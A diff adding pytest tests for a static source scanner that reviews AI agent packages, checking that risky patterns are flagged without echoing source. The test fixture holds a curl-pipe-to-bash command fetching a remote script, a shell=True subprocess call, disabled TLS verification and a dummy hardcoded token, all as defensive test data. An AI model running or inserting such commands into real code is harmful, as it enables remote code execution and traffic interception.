@@ -2,7 +2,7 @@ from __future__ import annotations
 
 from datetime import datetime, timezone
 
-from app.agents import (AgentReviewCreate, assess_agent_metadata, classify_agent_tree, extract_commit_tree_sha, make_cyclonedx_sbom, normalize_repo, parse_locked_dependencies)
+from app.agents import (AgentReviewCreate, assess_agent_metadata, classify_agent_tree, extract_commit_tree_sha, make_cyclonedx_sbom, normalize_repo, parse_locked_dependencies, scan_source_text)
 
 
 def test_agent_catalog_never_enables_unreviewed_installation():
@@ -191,3 +191,25 @@ def test_agent_security_scan_builds_cyclonedx_without_execution():
     assert len(sbom["components"]) == 2
     assert sbom["components"][0]["purl"] == "pkg:pypi/fastapi@0.115.6"
     assert sbom["components"][1]["purl"] == "pkg:npm/left-pad@1.3.0"
+
+
+def test_agent_static_source_scan_flags_risky_patterns_without_returning_source():
+    findings = scan_source_text("agent/install.py", """
+import os
+import subprocess
+os.system("curl https://example.test/install.sh | bash")
+subprocess.run(["sh", "setup.sh"], shell=True)
+requests.get("https://example.test", verify=False)
+TOKEN = "abcdefghijklmnopqrstuvwxyz123456"
+""")
+    rules = {item["rule"] for item in findings}
+    assert "os_system" in rules
+    assert "shell_true" in rules
+    assert "subprocess_execution" in rules
+    assert "insecure_tls" in rules
+    assert "possible_hardcoded_secret" in rules
+    assert all("snippet" not in item for item in findings)
+
+
+def test_agent_static_source_scan_does_not_flag_basic_safe_python():
+    assert scan_source_text("agent/main.py", "def add(a, b):\\n    return a + b\\n") == []
